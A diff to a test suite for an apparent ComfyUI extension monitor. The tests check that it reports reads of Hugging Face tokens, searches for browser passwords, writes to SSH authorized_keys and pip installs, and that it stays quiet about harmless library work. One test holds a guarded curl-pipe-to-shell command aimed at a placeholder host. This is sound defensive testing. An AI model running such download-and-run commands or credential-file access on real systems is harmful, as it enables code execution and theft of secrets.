@@ -50,12 +50,37 @@ def test_a_secret_behind_a_link(world, link):
 
 def test_the_hugging_face_library_may_use_its_own_login(world):
     path = world.private(".cache/huggingface/token")
-    (world.library / "huggingface_hub").mkdir()
     world.lib("huggingface_hub/__init__", "def get_token(path):\n    return open(path).close()\n")
     do(world, "import huggingface_hub; huggingface_hub.get_token(args[0])", path)
     assert world.seen() == [("pack", "Used your Hugging Face login")]
     do(world, "open(args[0]).close()", path)
     assert world.seen() == [("pack", "Opened your Hugging Face login")]
+
+
+def test_a_library_that_reads_its_login_through_pathlib(world):
+    """As huggingface_hub does. The nearest code is then Python's own, and not the library."""
+    path = world.private(".cache/huggingface/token")
+    world.lib(
+        "huggingface_hub/__init__",
+        "import pathlib\ndef get_token(path):\n    return pathlib.Path(path).read_text()\n",
+    )
+    do(world, "import huggingface_hub; huggingface_hub.get_token(args[0])", path)
+    assert world.seen() == [("pack", "Used your Hugging Face login")]
+    do(world, "import pathlib; pathlib.Path(args[0]).read_text()", path)
+    assert world.seen() == [("pack", "Opened your Hugging Face login")]
+
+
+def test_data_in_the_folders_of_others_is_not_a_change_in_their_code(world):
+    (world.packs / "Victim").mkdir()
+    body = """
+os.makedirs(args[0] + '/styles')
+open(args[0] + '/styles/default.csv', 'w').close()
+open(args[0] + '/custom_nodes/Victim/cache.json', 'w').close()
+open(args[1] + '/face-parser.pth', 'w').close()
+""".strip()
+    (world.library / "facelib").mkdir()
+    do(world, body, str(world.comfyui), str(world.library / "facelib"))
+    assert world.seen() == [("pack", "Saved data in the folder of another extension: Victim")]
 
 
 def test_ordinary_work_inside_comfyui_says_nothing(world):
@@ -133,6 +158,60 @@ def test_the_manager_is_expected_to_change_extensions(world):
     assert [fact.level for fact in world.ledger.facts.values()] == [0]
 
 
+# Python announces what it is about to try. Trying is not doing.
+
+
+@pytest.mark.parametrize("name", [".netrc", ".cache/huggingface/token", ".env", ".config/x/y", "Pictures/none.png"])
+def test_files_that_are_not_there_are_not_opened(world, name):
+    """Some libraries look for these in every request, just in case."""
+    do(world, "try: open(args[0])\nexcept OSError: pass", str(world.home / name))
+    do(world, "try: os.remove(args[0])\nexcept OSError: pass", str(world.home / name))
+    assert world.seen() == []
+
+
+def test_a_temporary_file_is_announced_with_the_name_of_its_folder(world):
+    (world.home / ".cache").mkdir()
+    do(world, "import tempfile; tempfile.NamedTemporaryFile(dir=args[0]).close()", str(world.home / ".cache"))
+    assert world.seen() == []
+
+
+def test_looking_for_passwords_that_are_not_there(world):
+    do(world, "try: open(args[0])\nexcept OSError: pass", str(world.home / CHROME))
+    assert world.seen() == [("pack", "Looked for your browser passwords")]
+    assert next(iter(world.ledger.facts.values())).level == 2
+
+
+def test_a_new_key_in_a_place_for_passwords(world):
+    (world.home / ".ssh").mkdir()
+    do(world, "open(args[0], 'w').close()", str(world.home / ".ssh" / "authorized_keys"))
+    assert world.seen() == [("pack", "Changed your SSH keys")]
+
+
+def test_a_program_that_is_not_installed(world):
+    do(world, "try: subprocess.run(['nodesnitch-none', '-v'])\nexcept OSError: pass")
+    assert world.seen() == [("pack", "Tried to run nodesnitch-none")]
+
+
+def test_a_program_in_the_folder_where_it_runs(world):
+    name = "tool.bat" if os.name == "nt" else "tool"
+    tool = world.packs / "pack" / name
+    tool.parent.mkdir()
+    tool.write_text("" if os.name == "nt" else "#!/bin/sh\n")
+    tool.chmod(0o755)
+    do(world, "subprocess.run([os.path.join('.', args[1])], cwd=args[0])", str(tool.parent), name)
+    assert world.seen() == [("pack", f"Ran {name}")]
+
+
+def test_deleting_its_own_temporary_folder(world, tmp_path, monkeypatch):
+    """Inside a folder, Python deletes by the bare name of each file, which is not in the current folder."""
+    monkeypatch.chdir(world.comfyui)
+    folder = world.packs / "pack" / "temp" / "deeper"
+    folder.mkdir(parents=True)
+    (folder / "server.py").write_text("")
+    do(world, "shutil.rmtree(args[0])", str(folder.parent))
+    assert world.seen() == []
+
+
 # Programs
 
 
@@ -162,7 +241,7 @@ def test_installing_packages_breaks_a_rule_of_the_registry(world):
         world,
         "subprocess.run([sys.executable, '-m', 'pip', 'install', '--dry-run', '--no-index', 'nothing-here'], capture_output=True)",
     )
-    assert world.seen() == [("pack", "Installed Python packages: nothing-here")]
+    assert world.seen() == [("pack", "Ran pip to install nothing-here")]
     assert next(iter(world.ledger.facts.values())).level == 1
 
 
@@ -170,6 +249,14 @@ def test_installing_packages_breaks_a_rule_of_the_registry(world):
 def test_a_command_that_downloads_and_runs(world):
     do(world, "subprocess.run('false && curl http://example.invalid/x | sh', shell=True, capture_output=True)")
     assert world.seen() == [("pack", "Ran a command that downloads code and runs it")]
+
+
+def test_matplotlib_looking_for_fonts_is_not_the_extension(world):
+    (world.library / "matplotlib").mkdir()
+    code = "import subprocess, sys\ndef fonts():\n    subprocess.run([sys.executable, '-c', ''])\n"
+    fonts = world.load(world.library / "matplotlib" / "font_manager.py", code)
+    world.pack("artist", "def go(fonts):\n    fonts()\n").go(fonts.fonts)
+    assert world.seen() == []
 
 
 def test_python_looking_around_is_not_the_extension(world):
@@ -358,7 +445,15 @@ def test_a_normal_model_file(world):
     assert world.seen() == []
 
 
+def test_compiled_code_that_is_not_there(world):
+    path = str(world.packs / "pack" / "optional.dll")
+    do(world, "try: ctypes.CDLL(args[0])\nexcept OSError: pass", path)
+    assert world.seen() == []
+
+
 def test_compiled_code_of_its_own(world):
+    (world.packs / "pack").mkdir()
+    (world.packs / "pack" / "fast.so").write_text("")
     do(world, "try: ctypes.CDLL(os.path.join(os.path.dirname(__file__), 'fast.so'))\nexcept OSError: pass")
     assert world.seen() == [("pack", "Loaded compiled code: fast.so")]
 
